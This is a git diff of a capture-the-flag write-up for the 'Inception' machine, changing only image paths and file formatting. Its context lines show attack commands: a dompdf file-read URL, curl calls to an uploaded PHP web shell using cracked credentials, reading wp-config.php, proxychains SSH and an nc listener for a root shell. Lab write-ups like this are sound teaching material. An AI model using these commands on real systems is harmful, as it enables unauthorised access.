@@ -1,4 +1,4 @@
----
+﻿---
 layout: writeup
 title: "Inception"
 subtitle: "From an exposed dompdf version to a WebDAV upload, a Squid proxy into the internal network, and root through a cron-run apt hook."
@@ -24,7 +24,7 @@ PORT     STATE SERVICE     REASON         VERSION
 
 Port 80 is a signup page and port 3128 is a Squid proxy.
 
-![The landing page on port 80](/assets/writeups/inception/01-homepage.png)
+![The landing page on port 80]({{ site.baseurl }}/assets/writeups/inception/01-homepage.png)
 
 Next, I brute forced directories with ffuf.
 
@@ -53,7 +53,7 @@ http://example/dompdf.php?input_file=php://filter/read=convert.base64-encode/res
 
 The vulnerability requires the configuration flag `DOMPDF_ENABLE_PHP` to be set.
 
-![Burp Repeater showing the LFI request against /etc/passwd](/assets/writeups/inception/02-lfi-burp-request.png)
+![Burp Repeater showing the LFI request against /etc/passwd]({{ site.baseurl }}/assets/writeups/inception/02-lfi-burp-request.png)
 
 And indeed it works. The response is base64, so I decoded it:
 
@@ -97,7 +97,7 @@ The only real user on the box is `cobb`.
 
 After spending a lot of time trying to get RCE through the LFI, I went back over my steps and started checking for web config files in the webroot.
 
-![The Apache virtual host config, which exposes the WebDAV path and the password file](/assets/writeups/inception/03-apache-webdav-config.png)
+![The Apache virtual host config, which exposes the WebDAV path and the password file]({{ site.baseurl }}/assets/writeups/inception/03-apache-webdav-config.png)
 
 That's how I found this file:
 
@@ -107,7 +107,7 @@ That's how I found this file:
 
 The Apache config also exposes `/webdav_test_inception`, protected with Basic auth.
 
-![The 403 Forbidden response for /webdav_test_inception](/assets/writeups/inception/04-webdav-forbidden.png)
+![The 403 Forbidden response for /webdav_test_inception]({{ site.baseurl }}/assets/writeups/inception/04-webdav-forbidden.png)
 
 The hash in `webdav.passwd` is an Apache MD5 (`apr1`) hash, and it cracks quickly:
 
@@ -125,7 +125,7 @@ curl -u 'webdav_tester:babygurl69' "http://inception.htb/webdav_test_inception/p
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
-![Running id through the uploaded PHP shell, confirming code execution as www-data](/assets/writeups/inception/05-webdav-code-execution.png)
+![Running id through the uploaded PHP shell, confirming code execution as www-data]({{ site.baseurl }}/assets/writeups/inception/05-webdav-code-execution.png)
 
 That gives us code execution as `www-data`.
 
@@ -135,7 +135,7 @@ After enumerating for a while, I found a WordPress directory on the box. Its `wp
 curl -u 'webdav_tester:babygurl69' "http://inception.htb/webdav_test_inception/php_shell.php?cmd=cat+/var/www/html/wordpress_4.8.3/wp-config.php"
 ```
 
-![wp-config.php showing the database password for root](/assets/writeups/inception/06-wp-config.png)
+![wp-config.php showing the database password for root]({{ site.baseurl }}/assets/writeups/inception/06-wp-config.png)
 
 ```
 root:VwPddNh7xMZyDQoByQL4
@@ -163,7 +163,7 @@ Then I connected to SSH on the box's loopback, through the proxy, as `cobb`:
 proxychains4 ssh cobb@127.0.0.1
 ```
 
-![SSH as cobb through proxychains](/assets/writeups/inception/07-ssh-via-proxychains.png)
+![SSH as cobb through proxychains]({{ site.baseurl }}/assets/writeups/inception/07-ssh-via-proxychains.png)
 
 That's the foothold as `cobb`.
 
@@ -191,7 +191,7 @@ Direct neighbour       63   -> 1 hop
 
 Two hops suggests a container, with the main subnet still out there.
 
-![ifconfig on the container, showing it's on 192.168.0.10](/assets/writeups/inception/08-ifconfig-container.png)
+![ifconfig on the container, showing it's on 192.168.0.10]({{ site.baseurl }}/assets/writeups/inception/08-ifconfig-container.png)
 
 The container sits on `192.168.0.0/24`, so I ran a ping sweep to find the other hosts:
 
@@ -254,7 +254,7 @@ local: crontab remote: crontab
 826 bytes received in 0.00 secs (3.5484 MB/s)
 ```
 
-![The crontab on the host, showing apt update running every five minutes as root](/assets/writeups/inception/09-crontab.png)
+![The crontab on the host, showing apt update running every five minutes as root]({{ site.baseurl }}/assets/writeups/inception/09-crontab.png)
 
 The crontab runs apt as root:
 
@@ -291,6 +291,7 @@ Listener on the container, then wait for the next cron run:
 nc -lvnp 9001
 ```
 
-![The root shell from the apt hook, with the 00aptabuse file in place](/assets/writeups/inception/10-root-shell-apt-abuse.png)
+![The root shell from the apt hook, with the 00aptabuse file in place]({{ site.baseurl }}/assets/writeups/inception/10-root-shell-apt-abuse.png)
 
 The connection came back as root on the host. That completes the box.
+
